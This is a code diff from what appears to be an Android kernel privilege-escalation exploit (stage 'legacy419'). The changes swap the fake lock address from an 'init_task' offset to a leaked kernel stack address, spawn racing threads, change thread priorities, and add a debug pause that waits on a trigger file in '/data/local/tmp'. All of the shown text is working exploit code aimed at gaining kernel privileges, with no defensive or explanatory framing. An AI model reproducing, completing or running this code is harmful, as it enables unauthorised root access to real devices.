@@ -416,11 +416,7 @@ namespace lsprivilege::session::backend {
             for (int i = 0; i < 3000 && !s.stack_base; i++) ms(1);
             if (!s.stack_base) { log_sync("[-] legacy419: stage W stack leak failed\n"); return false; }
             log_sync("legacy419: stage stack=%016llx\n", (unsigned long long) s.stack_base);
-            /* Diagnostic: use init_task.pi_waiters (guaranteed-zero
-             * rb_root_cached/pi_top_task/pi_blocked_on region) instead of
-             * W's stack page, to test whether the stack-derived fake lock is
-             * the trigger fault. */
-            s.fake_lock = s.text + s.init_task + 0x898;
+            s.fake_lock = s.stack_base + 0x100;
             s.lock = s.fake_lock;
             pthread_create(&thH, nullptr, h_thr, &s);
             pthread_create(&thT1, nullptr, t1_thr, &s);
@@ -459,6 +455,16 @@ namespace lsprivilege::session::backend {
                     (unsigned long long) s.dbg_pc, (unsigned long long) s.dbg_right,
                     (unsigned long long) s.dbg_task, (unsigned long long) s.dbg_lock,
                     (unsigned) s.dbg_prio, s.t2_ret, s.w_ret);
+            {
+                volatile int *vf = f;
+                log_sync("legacy419: PAUSED tid_w=%d tid_hb=%d stack=%016llx f=%08x,%08x,%08x,%08x,%08x,%08x t1_ret=%d t1_done=%d\n",
+                        s.tid_w, s.tid_hb, (unsigned long long) s.stack_base,
+                        vf[0], vf[1], vf[2], vf[3], vf[4], vf[5], s.t1_ret, s.t1_done);
+                for (int i = 0; i < 30000; i++) {
+                    if (access("/data/local/tmp/port_go", F_OK) == 0) break;
+                    ms(1);
+                }
+            }
             {
                 errno = 0;
                 const int pr = setpriority(PRIO_PROCESS, (id_t) s.tid_hb, -10);
